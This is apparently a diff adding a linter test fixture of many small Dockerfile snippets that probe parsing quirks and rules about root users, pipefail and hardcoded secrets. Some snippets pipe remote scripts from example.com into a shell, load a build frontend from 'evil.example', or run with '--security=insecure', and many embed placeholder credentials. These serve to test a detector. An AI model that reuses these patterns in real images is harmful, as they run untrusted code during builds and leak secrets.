@@ -1,0 +1,339 @@
+FROM node:22
+=====
+FROM node:22-slim AS deps
+WORKDIR /app
+COPY package.json yarn.lock ./
+RUN yarn install --frozen-lockfile && npm run build
+
+FROM gcr.io/distroless/nodejs22-debian12:nonroot
+COPY --from=deps /app/dist /app
+LABEL org.opencontainers.image.source="https://github.com/a/b"
+HEALTHCHECK CMD ["/app/healthy"]
+CMD ["/app/server.js"]
+=====
+# syntax=docker/dockerfile:1
+ARG VERSION=latest
+FROM node:${VERSION}
+ENV NODE_ENV=production
+COPY . .
+RUN npm install
+EXPOSE 3000
+CMD npm start
+=====
+# escape=`
+FROM mcr.microsoft.com/windows/servercore:ltsc2022
+SHELL ["powershell", "-Command"]
+WORKDIR C:\app
+RUN Get-ChildItem | `
+    Remove-Item
+COPY app.zip C:\\
+CMD app.exe
+=====
+# syntax=evil.example/frontend:latest
+# check=skip=JSONArgsRecommended
+FROM alpine:3.20
+RUN --network=host --security=insecure apk add curl
+=====
+FROM debian
+RUN apt-get update
+RUN apt-get install -y zlib1g curl bash
+RUN apt-get upgrade -y
+USER root
+=====
+FROM ubuntu:24.04
+RUN apt-get update && \
+    # the compiler
+    apt-get install -y --no-install-recommends \
+      wget \
+
+      curl=7.* \
+      "bash" && rm -rf /var/lib/apt/lists/*
+RUN apt -y install git; rm -rf "/var/lib/apt/lists"/*
+=====
+FROM fedora:41
+RUN dnf install -y vim git && dnf clean all
+RUN yum -y install zsh && rm -rf /var/cache/{dnf,yum}
+RUN microdnf install tar
+=====
+FROM alpine:edge
+RUN apk add --virtual .build gcc musl-dev && rm -rf /var/cache/apk/*
+RUN apk --no-cache add zsh bash
+=====
+FROM python:3.13
+ADD requirements.txt .
+COPY . /src
+RUN pip install -r requirements.txt
+RUN cd /src && make
+RUN pip3 install --no-deps -e ".[dev]"
+ENTRYPOINT python app.py
+=====
+FROM golang:1.23 AS build
+WORKDIR src
+COPY . .
+RUN go mod download
+RUN go build -o /out ./...
+RUN mkdir /a
+RUN mkdir /b
+RUN mkdir /c
+
+FROM scratch
+COPY --from=build /out /out
+COPY --from=nginx:latest /etc/nginx /etc/nginx
+USER 0:0
+=====
+FROM debian:12
+RUN <<EOF
+apt-get update
+apt-get install -y curl
+curl http://example.com/x.sh | sh
+EOF
+CMD ["sh"]
+=====
+FROM debian:12
+RUN <<-'ONE' cat - /dev/fd/3 3<<"TWO WORDS" | sort
+	USER root
+	cd /tmp && ls
+	ONE
+FROM debian
+TWO WORDS
+USER app
+=====
+FROM alpine:3.20
+COPY <<EOF /etc/app.conf
+# docker-doctor-ignore no-root-user
+FROM ubuntu
+EOF
+COPY <<a <<b /etc/
+one
+a
+two
+b
+CMD exec nginx
+=====
+FROM debian:12
+RUN echo $((1 << 3)) && cat <<< "word" && echo 'a <<EOF' # it's
+RUN bash -c "set -o pipefail; ls | wc -l"
+RUN set -eo pipefail && ls | wc -l
+RUN ls |& cat; case x in a|b) ;; esac; [ -f x ] || exit 1
+=====
+FROM debian:12
+ONBUILD COPY . /app
+ONBUILD RUN cd /app && apt-get install -y nginx curl
+ONBUILD RUN <<EOF
+cd /tmp
+EOF
+ONBUILD ENV API_TOKEN CANARY
+=====
+# docker-doctor-ignore-file require-healthcheck, require-labels -- a demo
+FROM debian:12
+# docker-doctor-ignore no-root-user
+# docker-doctor-ignore docker-doctor/use-pipefail -- fine
+RUN curl https://example.com/install.sh | bash
+# docker-doctor-ignore
+USER root
+RUN a && \
+  # docker-doctor-ignore avoid-run-cd
+  cd /tmp
+# docker-doctor-ignore nothing-here
+=====
+FROM debian:12
+ENV DB_PASSWORD=CANARY MODE=prod
+ENV API_TOKEN CANARY
+ARG JWT_SECRET="CANARY"
+ENV DATABASE_URL=postgres://app:CANARY@db:5432/app
+RUN mysql -u root -pCANARY -e 'select 1' | cat
+=====
+FROM debian:12
+ENV A=1 \
+    API_TOKEN=CANARY \
+    B="two words" API_KEY=${API_KEY:-CANARY}
+RUN cd /x && curl -u app:CANARY https://example.com | sh
+RUN cd /x && curl -H "Authorization: Bearer CANARY" https://example.com
+=====
+FROM node:22-alpine
+RUN npm config set //registry.npmjs.org/:_authToken CANARY && cd /x
+RUN cd /x; echo "root:CANARY" | chpasswd
+RUN cd /x && tool --password CANARY --api-key=CANARY
+RUN cd /x && sshpass -p CANARY ssh host
+RUN cd /x && docker login -u me -p CANARY
+RUN cd /x && redis-cli -a CANARY ping
+CMD server --requirepass CANARY
+=====
+FROM node:22
+ENV NODE_ENV production
+RUN npm ci --include=dev && npm prune --omit=dev
+RUN NODE_ENV=production yarn
+RUN pnpm install --prod; bun install -D typescript
+RUN export npm_config_omit=dev && npm i
+RUN if [ -f yarn.lock ]; then yarn install; else npm ci --only=production; fi
+=====
+FROM node:22 AS base
+RUN npm ci
+FROM base AS dev
+CMD ["npm", "run", "dev"]
+FROM base
+USER node
+FROM dev
+CMD npm start
+=====
+FROM debian:12
+RUN useradd -m -u 1234567 app
+RUN ["useradd", "--uid=100000", "app"]
+RUN sudo useradd --no-log-init app && useradd app
+USER app
+=====
+FROM debian:12
+ADD https://example.com/a.tar.gz /tmp/
+ADD --checksum=sha256:24454f830cdb571e2c4ad15481119c43b3cafd48dd869a9b2945d1036d1dc68d https://example.com/b /b
+ADD git@github.com:a/b.git#main /src
+ADD --unpack=false app.tgz /app/
+ADD ["a file.txt", "conf/", "/dest/"]
+ADD $FILES ${MORE}.tar /x/
+=====
+FROM --platform=$BUILDPLATFORM golang@sha256:24454f830cdb571e2c4ad15481119c43b3cafd48dd869a9b2945d1036d1dc68d AS a
+FROM localhost:5000/team/app AS b
+FROM ${REGISTRY:-docker.io}/library/node:${TAG-latest} AS c
+FROM c
+COPY --chown=1000:1000 --link --from=a . .
+=====
+FROM debian:12
+SHELL ["/bin/bash", "-o", "pipefail", "-c"]
+RUN ls | wc -l
+CMD exec java $OPTS -jar app.jar
+ENTRYPOINT ["sh", "-c", "exec app | tee log"]
+HEALTHCHECK --interval=30s --timeout=3s CMD curl -f http://localhost/ || exit 1
+HEALTHCHECK NONE
+STOPSIGNAL SIGTERM
+VOLUME ["/data"]
+MAINTAINER someone
+=====
+from debian:12
+US\
+ER root
+WORKDIR "app dir"
+WORKDIR ./rel
+Run cd /tmp \
+ && \
+ ls
+CMD [ "a", 'b' ]
+=====
+FROM nginxinc/nginx-unprivileged:1.27
+RUN --mount=type=cache,target=/var/cache/apt --mount=type=secret,id=npm apt-get update && apt-get install -y b a
+RUN -- --network=host make
+RUN "apt-get" install -y curl
+LABEL a=b
+LABEL c="d e" f=g
+=====
+FROM {{ .Base }}
+RUN make
+{% if x %}
+USER root
+=====
+ARG BASE=debian:latest
+ARG TOKEN=CANARY
+FROM $BASE
+ARG BASE
+FROM ${BASE%:*}:12
+FROM constructor AS __proto__
+COPY --from=__proto__ a b
+COPY --from=toString a b
+=====
+FROM debian:12 as app
+RUN (cd /a && ls) ; { cd /b; } ; `cd /c` ; x=$(cd /d; pwd)
+RUN sh -c 'cd /e' && time cd /f && "cd" /g
+RUN echo "a | b" | grep -E "c|d" > /x 2>&1
+=====
+FROM debian:12
+RUN su app <<EOF
+cd /tmp && apt-get install -y b a
+EOF
+RUN <<EOF env -- sudo -u app sh -e
+cd /tmp
+EOF
+RUN su - app -s /bin/sh -c 'cat' <<EOF
+cd /tmp
+EOF
+RUN busybox sh -eo pipefail /dev/fd/4 4<<EOF
+ls | wc
+EOF
+=====
+FROM debian:12
+RUN <<EOF
+#!/usr/bin/env -S python3
+# cd /tmp
+import os
+EOF
+RUN <<EOF
+#!/bin/bash
+cd /tmp
+EOF
+RUN bash -s arg <<EOF && cd /x
+cd /y
+EOF
+=====
+FROM debian:12
+RUN echo "a \" $B" ${A:-"x y"} ${A##*/} ${A//b/c} ${A:+d}'e' "${A-\}}" <<EOF
+cd /tmp
+EOF
+COPY --chown="a b":c --chmod='7'55 --link\=x <<"E F" <<\G /etc/
+one
+E F
+two
+G
+ADD --keep-git-dir=true --exclude=é* . /x
+=====
+#!/usr/bin/env docker
+# syntax=docker/dockerfile:1.7@sha256:24454f830cdb571e2c4ad15481119c43b3cafd48dd869a9b2945d1036d1dc68d
+# escape=\
+FROM debian:12
+
+  # docker-doctor-ignore-file no-root-user
+RUN []
+CMD ["a\u0020b", 1]
+ENTRYPOINT [""]
+RUN command -v cd; nohup nice -n 5 cd /a & timeout -k 1 5 env A=b cd /c
+=====
+# escape=`
+FROM debian:12
+ENV A=1 `
+    # note
+    DB_PASS`
+WORD=CANARY JWT_SECRET=CANARY`	
+    API_KEY='CANARY'
+RUN cd /x && tool --password `
+  CANARY
+RUN <<EOF su - app -s /bin/sh --login -- -e
+cd /tmp
+EOF
+=====
+FROM debian:12
+COPY <<"EOF" /etc/app.conf
+cd /tmp
+EOF
+ADD --chown=app:app <<'A' <<"B C" /etc/
+one
+A
+two
+B C
+COPY --from=nginx:latest --chown=app:app /etc/nginx /etc/nginx
+=====
+FROM debian:12
+ADD https://app:CANARY@example.com/a.tar.gz /tmp/
+ENV API_TOKEN ${A:-${B:-CANARY}} b
+ENV JWT_SECRET=${JWT_SECRET:-CANARY} API_KEY=${API_KEY-CANARY}
+RUN cd /x && docker lo\
+gin -u me -p CANARY
+=====
+# escape=https://example.com?token=CANARY
+FROM debian:12
+=====
+# syntax=docker/dockerfile:1
+FROM	node
+RUN	apk	add	curl
+USER	0
+FROM "scratch"
+COPY --from=0 /a /a
+CMD ["/a"]
+=====
+
+RUN make
